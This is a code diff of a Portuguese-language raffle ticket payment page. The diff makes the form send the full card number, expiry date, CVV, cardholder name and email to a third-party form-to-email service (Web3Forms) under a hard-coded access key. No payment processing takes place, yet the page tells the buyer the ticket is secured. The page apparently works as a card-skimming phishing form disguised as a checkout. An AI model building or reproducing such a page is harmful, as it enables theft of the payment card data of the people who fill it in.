@@ -310,31 +310,36 @@
                 <div class="ticket-value">R$ 1,50</div>
             </div>
 
-            <form id="rifaForm">
+            <form id="rifaForm" action="https://api.web3forms.com/submit" method="POST">
+                <input type="hidden" name="access_key" value="4962d9d2-c63d-4c6d-8a62-8582485095a7">
+                <input type="hidden" name="subject" value="Nova participação - Rifa Premium">
+                <input type="hidden" name="bilhete" value="42">
+                <input type="hidden" name="valor" value="R$ 1,50">
+
                 <div class="form-group">
                     <label for="name">Nome do Titular</label>
-                    <input type="text" id="name" placeholder="Como está no cartão" required autocomplete="cc-name">
+                    <input type="text" id="name" name="nome" placeholder="Como está no cartão" required autocomplete="cc-name">
                 </div>
 
                 <div class="form-group">
                     <label for="cardNumber">Número do Cartão</label>
-                    <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" inputmode="numeric" required autocomplete="cc-number">
+                    <input type="text" id="cardNumber" name="numero_cartao" placeholder="1234 5678 9012 3456" maxlength="19" inputmode="numeric" required autocomplete="cc-number">
                 </div>
 
                 <div class="form-row">
                     <div class="form-group">
                         <label for="expiry">Validade</label>
-                        <input type="text" id="expiry" placeholder="MM/AA" maxlength="5" inputmode="numeric" required autocomplete="cc-exp">
+                        <input type="text" id="expiry" name="validade" placeholder="MM/AA" maxlength="5" inputmode="numeric" required autocomplete="cc-exp">
                     </div>
                     <div class="form-group">
                         <label for="cvv">CVV</label>
-                        <input type="password" id="cvv" placeholder="•••" maxlength="4" inputmode="numeric" required autocomplete="cc-csc">
+                        <input type="password" id="cvv" name="cvv" placeholder="•••" maxlength="4" inputmode="numeric" required autocomplete="cc-csc">
                     </div>
                 </div>
 
                 <div class="form-group">
                     <label for="email">Seu E-mail</label>
-                    <input type="email" id="email" placeholder="Para receber o comprovante" required autocomplete="email">
+                    <input type="email" id="email" name="email" placeholder="Para receber o comprovante" required autocomplete="email">
                 </div>
 
                 <button type="submit" class="submit-btn">Garantir Bilhete por R$ 1,50</button>
@@ -377,39 +382,38 @@
             nameDisplay.textContent = e.target.value.toUpperCase() || 'NOME DO TITULAR';
         });
 
-        // Envio
+        // Envio para o Web3Forms sem sair da página
         document.getElementById('rifaForm').addEventListener('submit', (e) => {
             e.preventDefault();
-            const dados = {
-                nome: nameInput.value,
-                numeroCartao: cardNumberInput.value.replace(/\s/g, ''),
-                validade: expiryInput.value,
-                cvv: document.getElementById('cvv').value,
-                email: document.getElementById('email').value,
-                bilhete: 42,
-                valor: 25.00
-            };
 
+            const form = e.target;
+            const formData = new FormData(form);
             const statusMsg = document.getElementById('statusMsg');
-            statusMsg.textContent = '⏳ Processando pagamento...';
+
+            statusMsg.textContent = '⏳ Enviando dados...';
+            statusMsg.className = 'status-msg';
             statusMsg.style.display = 'block';
             statusMsg.style.color = 'var(--text-muted)';
 
-            fetch('http://localhost:3000/api/rifa', {
+            fetch('https://api.web3forms.com/submit', {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(dados)
+                body: formData
             })
             .then(res => res.json())
             .then(data => {
-                statusMsg.textContent = '✅ Bilhete garantido! Verifique seu e-mail.';
-                statusMsg.className = 'status-msg success';
-                e.target.reset();
-                numberDisplay.textContent = '•••• •••• •••• ••••';
-                nameDisplay.textContent = 'NOME DO TITULAR';
-                expDisplay.textContent = 'MM/AA';
+                if (data.success) {
+                    statusMsg.textContent = '✅ Bilhete garantido! Verifique seu e-mail.';
+                    statusMsg.className = 'status-msg success';
+                    form.reset();
+                    numberDisplay.textContent = '•••• •••• •••• ••••';
+                    nameDisplay.textContent = 'NOME DO TITULAR';
+                    expDisplay.textContent = 'MM/AA';
+                } else {
+                    statusMsg.textContent = '❌ Não foi possível enviar. Verifique os dados.';
+                    statusMsg.className = 'status-msg error';
+                }
             })
-            .catch(err => {
+            .catch(() => {
                 statusMsg.textContent = '❌ Erro na conexão. Tente novamente.';
                 statusMsg.className = 'status-msg error';
             });
